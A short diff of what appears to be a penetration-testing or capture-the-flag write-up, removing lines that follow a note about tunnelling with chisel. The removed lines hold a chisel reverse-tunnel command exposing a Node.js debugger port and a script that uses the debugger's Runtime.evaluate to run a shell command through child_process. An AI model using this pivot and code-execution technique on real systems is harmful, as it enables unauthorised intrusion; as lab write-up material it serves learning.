@@ -456,25 +456,3 @@ So download chisel on machine,
 And was able to create tunnel and got output.
 ![14](14.png)
 
-
-
-
-chisel client 192.168.169.31:8081 R:9229:127.0.0.1:9229
-
-
-
-const WebSocket = require('ws');
-
-const ws = new WebSocket('ws://127.0.0.1:9229/d42e9772-2b2d-45f9-a221-2d834654f5bd');
-
-ws.on('open', () => {
-  ws.send(JSON.stringify({
-    id: 1,
-    method: 'Runtime.evaluate',
-    params: {
-      expression: "require('child_process').execSync('id').toString()"
-    }
-  }));
-});
-
-ws.on('message', (data) => console.log(data.toString()));
